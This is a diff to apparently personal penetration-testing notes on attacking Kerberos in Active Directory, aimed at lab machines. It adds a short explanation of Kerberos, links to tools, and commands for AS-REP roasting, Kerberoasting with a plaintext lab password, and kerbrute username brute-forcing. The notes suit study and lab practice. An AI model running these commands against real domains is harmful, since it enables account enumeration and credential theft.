@@ -1,5 +1,12 @@
+# Description
+[Kerberos](https://en.wikipedia.org/wiki/Kerberos_(protocol)) is an authentication protocol, not authorization. In other words, it allows to identify each user, who provides a secret password, however, it does not validates to which resources or services can this user access. Kerberos is used in Active Directory. In this platform, Kerberos provides information about the privileges of each user, but it is responsibility of each service to determine if the user has access to its resources.
 
-Objective
+[Kerberos cheatsheet](https://gist.github.com/TarlogicSecurity/2f221924fef8c14a1d8e29f3cb5c5c4a)
+
+# Tools
+[kerbrute](https://github.com/ropnop/kerbrute)
+
+# Objective
 Find out usernames and credentials. Also check for known vulnerabilities to be exploited.
 
 # Walkthrough
@@ -15,5 +22,7 @@ impacket-GetNPUsers -dc-ip 10.10.10.179 -no-pass domain.com/username
 impacket-GetUserSPNs active.htb/svc_tgs:GPPstillStandingStrong2k18 -dc-ip 10.10.10.100 -request
 if clock skew too great → ntpdate 10.10.10.100
 
-Kerbrute
-/home/kali/go/bin/kerbrute userenum -d domain.com /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt --dc 10.10.10.179
+
+## Bruteforce users
+
+`/home/kali/go/bin/kerbrute userenum -d domain.com /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt --dc 10.10.10.179`
